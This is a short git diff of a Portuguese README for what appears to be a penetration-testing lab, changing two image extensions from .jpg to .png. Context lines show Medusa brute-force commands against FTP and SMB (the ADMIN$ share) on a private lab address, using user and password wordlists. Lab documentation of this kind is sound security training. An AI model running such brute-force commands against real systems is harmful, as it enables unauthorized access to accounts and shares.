@@ -60,7 +60,7 @@ Teste de autenticação concorrente com 6 *threads*:
 ```bash
 medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 ```
-![Medusa FTP](imagens/medusa.jpg)
+![Medusa FTP](imagens/medusa.png)
 
 ### 4. Validação Manual do Acesso FTP
 Confirmação de login (`230 Login successful`) via cliente nativo:
@@ -74,7 +74,7 @@ Teste contra compartilhamentos de rede (`ADMIN$`):
 ```bash
 medusa -h 192.168.56.101 -U users.txt -P pass.txt -M smbnt -t 4
 ```
-![Medusa SMB](imagens/smbnt.jpg)
+![Medusa SMB](imagens/smbnt.png)
 
 ---
 
